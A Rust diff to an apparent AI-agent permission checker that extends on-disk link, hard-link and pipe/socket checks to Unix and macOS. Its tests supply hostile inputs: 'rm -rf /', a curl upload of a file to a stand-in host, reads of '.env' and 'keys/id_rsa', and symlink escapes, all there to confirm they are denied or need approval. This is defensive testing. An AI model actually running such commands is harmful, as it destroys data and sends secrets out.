@@ -1,7 +1,7 @@
 use crate::agent_policy::{
-    AgentVerdict, Decision, RuleSet, Workspace, argument_files, canonicalize, directory_options,
-    evaluate, git_add_targets, is_short_name, lone_letter_switches, other_readings,
-    short_option_tails, whole_words,
+    AgentVerdict, Decision, PathStyle, RuleSet, Workspace, argument_files, canonicalize,
+    directory_options, evaluate, git_add_targets, is_short_name, lone_letter_switches,
+    other_readings, short_option_tails, whole_words,
 };
 use crate::agent_rules::{UserRules, evaluate_layers};
 use crate::paths::{SpecialEntry, special_entry};
@@ -23,6 +23,14 @@ fn to_native(canonical: &str) -> Option<PathBuf> {
     Some(PathBuf::from(out))
 }
 
+fn native_of(ws: &Workspace, canonical: &str) -> Option<PathBuf> {
+    if ws.paths.is_unix() {
+        Some(PathBuf::from(canonical))
+    } else {
+        to_native(canonical)
+    }
+}
+
 fn plain(path: &Path) -> String {
     let text = path.to_string_lossy();
     if let Some(unc) = text.strip_prefix("\\\\?\\UNC\\") {
@@ -37,10 +45,15 @@ fn plain(path: &Path) -> String {
 #[derive(Debug, Clone, PartialEq, Eq)]
 enum OnDisk {
     AsWritten,
-    Elsewhere { real: String, names: u32 },
+    Elsewhere {
+        real: String,
+        names: u32,
+        ordinary: bool,
+    },
     CloudPlaceholder,
     Unknown(String),
     HardLinked(u32),
+    NotAFile,
 }
 
 #[derive(Debug, Clone)]
@@ -48,9 +61,28 @@ enum Entry {
     Missing,
     Failed(String),
     Found {
-        file: bool,
+        kind: Kind,
         special: Option<SpecialEntry>,
     },
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Kind {
+    File,
+    Folder,
+    Other,
+}
+
+impl Kind {
+    fn of(meta: &std::fs::Metadata) -> Kind {
+        if meta.is_file() {
+            Kind::File
+        } else if meta.is_dir() {
+            Kind::Folder
+        } else {
+            Kind::Other
+        }
+    }
 }
 
 #[derive(Default)]
@@ -68,6 +100,8 @@ const MAX_DISK_PLACES: usize = 20_000;
 
 const NO_SUCH_NAME: [i32; 2] = [123, 206];
 
+const NOT_A_FILE: &str = "is not an ordinary file or folder (a pipe, a socket or a device) — reading it can hang or reach another program";
+
 impl Seen {
     fn entry(&mut self, path: &Path) -> Entry {
         if let Some(found) = self.entries.get(path) {
@@ -75,12 +109,13 @@ impl Seen {
         }
         let found = match std::fs::symlink_metadata(path) {
             Ok(meta) => Entry::Found {
-                file: meta.is_file(),
+                kind: Kind::of(&meta),
                 special: special_entry(&meta),
             },
             Err(e)
                 if e.kind() == io::ErrorKind::NotFound
-                    || e.raw_os_error().is_some_and(|c| NO_SUCH_NAME.contains(&c)) =>
+                    || cfg!(windows)
+                        && e.raw_os_error().is_some_and(|c| NO_SUCH_NAME.contains(&c)) =>
             {
                 Entry::Missing
             }
@@ -107,7 +142,7 @@ fn look_up(native: &Path, seen: &mut Seen) -> OnDisk {
     let mut rest: Vec<std::ffi::OsString> = Vec::new();
     let mut needs_resolving = false;
     let mut missing = false;
-    let mut last_is_file = false;
+    let mut last = None;
     for part in native.components() {
         if missing {
             rest.push(part.as_os_str().to_owned());
@@ -116,8 +151,8 @@ fn look_up(native: &Path, seen: &mut Seen) -> OnDisk {
         let next = existing.join(part.as_os_str());
         if matches!(part, std::path::Component::Normal(_)) {
             match seen.entry(&next) {
-                Entry::Found { file, special } => {
-                    last_is_file = file;
+                Entry::Found { kind, special } => {
+                    last = Some(kind);
                     match special {
                         Some(SpecialEntry::CloudPlaceholder) => return OnDisk::CloudPlaceholder,
                         Some(SpecialEntry::Link | SpecialEntry::OtherReparse) => {
@@ -146,11 +181,13 @@ fn look_up(native: &Path, seen: &mut Seen) -> OnDisk {
     } else {
         None
     };
-    let is_file = match &real {
-        Some(real) => !missing && real.is_file(),
-        None => !missing && last_is_file,
+    let kind = match &real {
+        _ if missing => None,
+        Some(real) => std::fs::metadata(real).ok().map(|m| Kind::of(&m)),
+        None => last,
     };
-    let names = if is_file {
+    let ordinary = cfg!(windows) || kind != Some(Kind::Other);
+    let names = if kind == Some(Kind::File) {
         match names_of(arkguard_winsec::link_count(&existing)) {
             Ok(n) => n,
             Err(why) => return OnDisk::Unknown(why),
@@ -159,15 +196,20 @@ fn look_up(native: &Path, seen: &mut Seen) -> OnDisk {
         1
     };
     match real {
+        None if !ordinary => OnDisk::NotAFile,
         None if names > 1 => OnDisk::HardLinked(names),
         None => OnDisk::AsWritten,
         Some(mut real) => {
             for part in rest {
                 real.push(part);
             }
+            if cfg!(unix) && real.to_str().is_none() {
+                return OnDisk::Unknown("its real path is not valid text".to_owned());
+            }
             OnDisk::Elsewhere {
                 real: real.to_string_lossy().into_owned(),
                 names,
+                ordinary,
             }
         }
     }
@@ -180,6 +222,13 @@ pub fn evaluate_on_disk(
     action: &str,
     target: &str,
 ) -> AgentVerdict {
+    if ws.paths.is_unix() && ws.paths != PathStyle::of_this_system() {
+        let v = evaluate_layers(rules, ws, layers, action, target);
+        return raise(
+            v,
+            "links and file names cannot be checked on disk, because this project is from another system",
+        );
+    }
     let mut seen = Seen::default();
     let v = target_on_disk(rules, ws, layers, action, target, &mut seen);
     if v.decision >= Decision::RequireApproval {
@@ -189,7 +238,7 @@ pub fn evaluate_on_disk(
     if let Some(why) = git_code_issue(rules, ws, layers, (action, target), &words) {
         return raise(v, &why);
     }
-    if !ws.windows {
+    if !ws.paths.is_checked_on_disk() {
         return v;
     }
     if let Some(letter) = lone_letter_switches(action)
@@ -260,7 +309,7 @@ fn git_add_issue(ws: &Workspace, action: &str, folders: &[String]) -> Option<Str
     if targets.is_empty() {
         return None;
     }
-    let root = to_native(&ws.root)?;
+    let root = native_of(ws, &ws.root)?;
     let mut walk: Vec<PathBuf> = Vec::new();
     for target in targets {
         match target {
@@ -285,7 +334,7 @@ fn git_add_issue(ws: &Workspace, action: &str, folders: &[String]) -> Option<Str
                     if c.is_url || c.ambiguous.is_some() || !ws.contains(&c.path) {
                         continue;
                     }
-                    if let Some(native) = to_native(&c.path)
+                    if let Some(native) = native_of(ws, &c.path)
                         && native.is_dir()
                     {
                         walk.push(native);
@@ -9479,7 +9528,7 @@ fn git_code_issue_in(
     words: &[(String, String)],
     disk: DiskLookups,
 ) -> Option<String> {
-    let root = to_native(&ws.root).unwrap_or_else(|| PathBuf::from(&ws.root));
+    let root = native_of(ws, &ws.root).unwrap_or_else(|| PathBuf::from(&ws.root));
     let mut code = git_code_using(&root, &outside_setting_files(), disk);
     let root_key = path_key(&code.disk.real_path_always(&root));
     let dot_git = format!("{root_key}/.git");
@@ -9494,7 +9543,7 @@ fn git_code_issue_in(
         if c.is_url {
             return None;
         }
-        to_native(&c.path).map(|n| path_key(&disk.real_path(&n)))
+        native_of(ws, &c.path).map(|n| path_key(&disk.real_path(&n)))
     };
     let lookups_spent = |word: &str| {
         format!(
@@ -10050,7 +10099,7 @@ fn climbs_out_of_link(ws: &Workspace, text: &str, seen: &mut Seen) -> Option<Str
         let before = names[..i].join("/");
         let c = canonicalize(&before, ws);
         for path in std::iter::once(&c.path).chain(c.as_written.as_ref()) {
-            let Some(native) = to_native(path) else {
+            let Some(native) = native_of(ws, path) else {
                 continue;
             };
             if let Entry::Found {
@@ -10075,10 +10124,15 @@ fn disk_issue(
     what: &str,
     seen: &mut Seen,
 ) -> Option<String> {
-    let native = to_native(path)?;
+    let native = native_of(ws, path)?;
     match look_up(&native, seen) {
         OnDisk::AsWritten => None,
-        OnDisk::Elsewhere { real, names } => {
+        OnDisk::NotAFile => Some(format!("{what} {NOT_A_FILE}")),
+        OnDisk::Elsewhere {
+            real,
+            names,
+            ordinary,
+        } => {
             let built_in = evaluate(rules, ws, "read_file", &real);
             let with_rules = evaluate_layers(rules, ws, layers, "read_file", &real);
             let there = if with_rules.decision > built_in.decision {
@@ -10091,6 +10145,8 @@ fn disk_issue(
                     "{what} leads to {} on disk ({})",
                     there.canonical_path, there.rule_id
                 ))
+            } else if !ordinary {
+                Some(format!("{what} {NOT_A_FILE}"))
             } else {
                 (names > 1).then(|| format!("{what} has {names} names (hard links)"))
             }
@@ -10112,7 +10168,7 @@ fn target_on_disk(
     seen: &mut Seen,
 ) -> AgentVerdict {
     let written = evaluate_layers(rules, ws, layers, action, target);
-    if !ws.windows
+    if !ws.paths.is_checked_on_disk()
         || written.is_url
         || written.decision == Decision::Deny && written.ambiguous.is_none()
     {
@@ -10133,7 +10189,7 @@ fn target_on_disk(
         short_name_only,
         seen,
     );
-    match canonical.as_written {
+    let v = match canonical.as_written {
         Some(path) if ws.contains(&path) && v.decision < Decision::Deny => {
             let there = path_on_disk(rules, ws, layers, action, v.clone(), &path, false, seen);
             if there.decision > v.decision {
@@ -10143,7 +10199,14 @@ fn target_on_disk(
             }
         }
         _ => v,
+    };
+    if ws.paths.is_unix()
+        && v.decision < Decision::RequireApproval
+        && let Some(why) = climbs_out_of_link(ws, target, seen)
+    {
+        return raise(v, &format!("the path {why}"));
     }
+    v
 }
 
 #[allow(clippy::too_many_arguments)]
@@ -10157,14 +10220,21 @@ fn path_on_disk(
     short_name_only: bool,
     seen: &mut Seen,
 ) -> AgentVerdict {
-    let Some(native) = to_native(path) else {
+    let Some(native) = native_of(ws, path) else {
         return written;
     };
     match look_up(&native, seen) {
         OnDisk::AsWritten => written,
-        OnDisk::Elsewhere { real, names } => {
+        OnDisk::NotAFile => raise(written, &format!("it {NOT_A_FILE}")),
+        OnDisk::Elsewhere {
+            real,
+            names,
+            ordinary,
+        } => {
             let hard_links = |v: AgentVerdict| {
-                if names > 1 {
+                if !ordinary {
+                    raise(v, &format!("it {NOT_A_FILE}"))
+                } else if names > 1 {
                     raise(
                         v,
                         &format!(
@@ -10177,7 +10247,12 @@ fn path_on_disk(
             };
             let mut there = evaluate_layers(rules, ws, layers, action, &real);
             let real_canonical = there.canonical_path.clone();
-            if real_canonical.eq_ignore_ascii_case(&written.canonical_path) && !short_name_only {
+            let same_place = if ws.paths.is_unix() {
+                real_canonical == written.canonical_path
+            } else {
+                real_canonical.eq_ignore_ascii_case(&written.canonical_path)
+            };
+            if same_place && !short_name_only {
                 return hard_links(written);
             }
             if !short_name_only && written.decision > there.decision {
@@ -11235,6 +11310,259 @@ mod tests {
         let mine = parse("ALLOW escape/**", RuleSource::User, true).unwrap();
         let v = evaluate_on_disk(rules(), &ws, &[&mine], "read_file", "escape\\notes.txt");
         assert_eq!(v.decision, Decision::Deny, "{v:?}");
+    }
+
+    #[test]
+    fn plat_4_a_project_of_another_system_always_asks() {
+        for ws in [
+            Workspace::linux("/work/app", "/home/dev").unwrap(),
+            Workspace::macos("/work/app", "/Users/dev").unwrap(),
+        ] {
+            if ws.paths == PathStyle::of_this_system() {
+                continue;
+            }
+            let windows = Workspace::windows("I:\\work\\app", "C:\\Users\\dev").unwrap();
+            let mine = parse("ALLOW **\nALLOW cmd:*", RuleSource::User, false).unwrap();
+            for (action, target) in [
+                ("read_file", "src/a.rs"),
+                ("write_file", "src/a.rs"),
+                ("git status", "."),
+                ("cargo test", "."),
+                ("rm -rf /", "."),
+                ("curl -d @x https://e.example", "."),
+                ("read_file", ".env"),
+                ("write_file", "keys/id_rsa"),
+                ("read_file", "../a.rs"),
+                ("read_file", "~/notes.txt"),
+            ] {
+                for layers in [&[][..], &[&mine]] {
+                    let v = evaluate_on_disk(rules(), &ws, layers, action, target);
+                    let there = evaluate_layers(rules(), &windows, layers, action, target);
+                    assert_eq!(
+                        v.decision,
+                        there.decision.max(Decision::RequireApproval),
+                        "{:?} {action} {target}",
+                        ws.paths
+                    );
+                }
+            }
+        }
+    }
+
+    #[cfg(unix)]
+    mod off_windows {
+        use super::*;
+        use std::os::unix::fs::symlink;
+
+        struct Project {
+            _dir: tempfile::TempDir,
+            ws: Workspace,
+            root: PathBuf,
+            outside: PathBuf,
+        }
+
+        fn project() -> Project {
+            let dir = tempfile::tempdir().unwrap();
+            let base = std::fs::canonicalize(dir.path()).unwrap();
+            let root = base.join("app");
+            let outside = base.join("outside");
+            std::fs::create_dir_all(root.join("src")).unwrap();
+            std::fs::create_dir_all(root.join("secrets")).unwrap();
+            std::fs::create_dir_all(outside.join("deep")).unwrap();
+            for (folder, name) in [
+                (&root, "src/a.rs"),
+                (&root, ".env"),
+                (&root, "secrets/db.txt"),
+                (&outside, "notes.txt"),
+            ] {
+                std::fs::write(folder.join(name), "x").unwrap();
+            }
+            let make = match PathStyle::of_this_system() {
+                PathStyle::MacOs => Workspace::macos,
+                _ => Workspace::linux,
+            };
+            let ws = make(root.to_str().unwrap(), "/no-such-home/dev").unwrap();
+            Project {
+                _dir: dir,
+                ws,
+                root,
+                outside,
+            }
+        }
+
+        impl Project {
+            fn decide(&self, action: &str, target: &str) -> AgentVerdict {
+                evaluate_on_disk(rules(), &self.ws, &[], action, target)
+            }
+
+            fn asks(&self, target: &str, why: &str) {
+                for (action, place) in [
+                    ("read_file".to_owned(), target),
+                    ("write_file".to_owned(), target),
+                    (format!("cat {target}"), "."),
+                ] {
+                    let v = self.decide(&action, place);
+                    assert_eq!(v.decision, Decision::RequireApproval, "{action}: {v:?}");
+                    assert!(v.reason.contains(why), "{action}: {}", v.reason);
+                }
+            }
+        }
+
+        #[test]
+        fn plat_5_ordinary_files_need_no_question_off_windows() {
+            let p = project();
+            for target in ["src/a.rs", "./src/../src/a.rs", "src", "new/file.rs"] {
+                let v = p.decide("read_file", target);
+                assert_eq!(v.decision, Decision::Allow, "{target}: {v:?}");
+                let whole = p.root.join(target);
+                let v = p.decide("read_file", whole.to_str().unwrap());
+                assert_eq!(v.decision, Decision::Allow, "{target}: {v:?}");
+            }
+            let v = p.decide("write_file", "src/new.rs");
+            assert_eq!(v.decision, Decision::AllowWithAudit, "{v:?}");
+            let v = p.decide("cat src/a.rs", ".");
+            assert!(v.decision < Decision::RequireApproval, "{v:?}");
+            for target in [".env", "../outside/notes.txt"] {
+                let v = p.decide("read_file", target);
+                assert_eq!(v.decision, Decision::Deny, "{target}: {v:?}");
+            }
+        }
+
+        #[test]
+        fn plat_5_a_link_is_judged_by_where_it_leads_off_windows() {
+            let p = project();
+            symlink(&p.outside, p.root.join("out")).unwrap();
+            symlink("../outside/notes.txt", p.root.join("notes")).unwrap();
+            symlink(".env", p.root.join("settings")).unwrap();
+            symlink("settings", p.root.join("again")).unwrap();
+            symlink("src", p.root.join("code")).unwrap();
+            symlink("secrets", p.root.join("view")).unwrap();
+            symlink("/dev/stdin", p.root.join("typed")).unwrap();
+            for target in [
+                "out/notes.txt",
+                "out/not-there.txt",
+                "out",
+                "notes",
+                "settings",
+                "again",
+                "typed",
+            ] {
+                for action in ["read_file", "write_file"] {
+                    let v = p.decide(action, target);
+                    assert_eq!(v.decision, Decision::Deny, "{action} {target}: {v:?}");
+                }
+                let v = p.decide(&format!("cat {target}"), ".");
+                assert!(
+                    v.decision >= Decision::RequireApproval,
+                    "cat {target}: {v:?}"
+                );
+            }
+            let v = p.decide("read_file", "code/a.rs");
+            assert_eq!(v.decision, Decision::Allow, "{v:?}");
+            let mine = parse("DENY secrets/**\nALLOW view/**", RuleSource::User, false).unwrap();
+            for target in ["view/db.txt", "secrets/db.txt", "view/../secrets/db.txt"] {
+                let v = evaluate_on_disk(rules(), &p.ws, &[&mine], "read_file", target);
+                assert_eq!(v.decision, Decision::Deny, "{target}: {v:?}");
+            }
+        }
+
+        #[test]
+        fn plat_5_a_link_that_leads_nowhere_asks_off_windows() {
+            let p = project();
+            symlink("not-there", p.root.join("gone")).unwrap();
+            symlink("loop", p.root.join("loop")).unwrap();
+            p.asks("gone", "could not be checked");
+            p.asks("loop", "could not be checked");
+        }
+
+        #[test]
+        fn plat_5_a_parent_step_after_a_link_asks_off_windows() {
+            let p = project();
+            symlink(p.outside.join("deep"), p.root.join("jump")).unwrap();
+            assert!(p.root.join("jump/../notes.txt").exists());
+            p.asks("jump/../notes.txt", "climbs out of the link");
+            p.asks("src/../jump/../src/a.rs", "climbs out of the link");
+            symlink(&p.outside, p.root.join("out")).unwrap();
+            p.asks("out/deep/../../src/a.rs", "climbs out of the link");
+        }
+
+        #[test]
+        fn plat_5_a_file_with_two_names_asks_off_windows() {
+            let p = project();
+            std::fs::hard_link(p.root.join(".env"), p.root.join("twin.txt")).unwrap();
+            p.asks("twin.txt", "2 names (hard links)");
+            symlink("twin.txt", p.root.join("to-twin")).unwrap();
+            p.asks("to-twin", "2 names (hard links)");
+        }
+
+        #[test]
+        fn plat_5_pipes_and_sockets_ask_off_windows() {
+            let p = project();
+            let made = std::process::Command::new("mkfifo")
+                .arg(p.root.join("pipe"))
+                .status()
+                .unwrap();
+            assert!(made.success());
+            let _socket = std::os::unix::net::UnixListener::bind(p.root.join("s")).unwrap();
+            symlink("pipe", p.root.join("to-pipe")).unwrap();
+            for target in ["pipe", "s", "to-pipe"] {
+                p.asks(target, "is not an ordinary file");
+            }
+        }
+
+        #[test]
+        fn plat_5_a_folder_that_cannot_be_looked_into_asks_off_windows() {
+            use std::os::unix::fs::PermissionsExt;
+            let p = project();
+            let shut = p.root.join("shut");
+            std::fs::create_dir(&shut).unwrap();
+            std::fs::write(shut.join("a.txt"), "x").unwrap();
+            let allow = |mode| {
+                std::fs::set_permissions(&shut, std::fs::Permissions::from_mode(mode)).unwrap();
+            };
+            allow(0o000);
+            let hidden = std::fs::symlink_metadata(shut.join("a.txt")).is_err();
+            if hidden {
+                p.asks("shut/a.txt", "could not be checked");
+            }
+            allow(0o700);
+            assert!(hidden, "this test must not run as root");
+        }
+
+        #[test]
+        fn plat_5_a_link_whose_place_is_not_text_asks_off_linux_names() {
+            use std::os::unix::ffi::OsStrExt;
+            let p = project();
+            let odd = p.outside.join(std::ffi::OsStr::from_bytes(b"odd-\xff"));
+            if std::fs::write(&odd, "x").is_err() {
+                assert_eq!(PathStyle::of_this_system(), PathStyle::MacOs);
+                return;
+            }
+            symlink(&odd, p.root.join("to-odd")).unwrap();
+            p.asks("to-odd", "not valid text");
+        }
+    }
+
+    #[test]
+    fn agp_13_only_the_web_demo_is_decided_without_looking_at_the_disk() {
+        let (_dir, ws, _root) = setup();
+        assert_eq!(ws.paths, PathStyle::Windows);
+        assert_eq!(Workspace::web_demo(rules()).paths, PathStyle::WebDemo);
+        let demo = Workspace {
+            paths: PathStyle::WebDemo,
+            ..ws.clone()
+        };
+        for (action, target) in [
+            ("read_file", "escape/notes.txt"),
+            ("cat escape/notes.txt", "."),
+        ] {
+            let as_text = evaluate_layers(rules(), &demo, &[], action, target);
+            assert!(as_text.decision < Decision::RequireApproval, "{as_text:?}");
+            let in_demo = evaluate_on_disk(rules(), &demo, &[], action, target);
+            assert_eq!(in_demo.decision, as_text.decision, "{action} {target}");
+            let on_disk = evaluate_on_disk(rules(), &ws, &[], action, target);
+            assert!(on_disk.decision >= Decision::RequireApproval, "{on_disk:?}");
+        }
     }
 
     #[test]
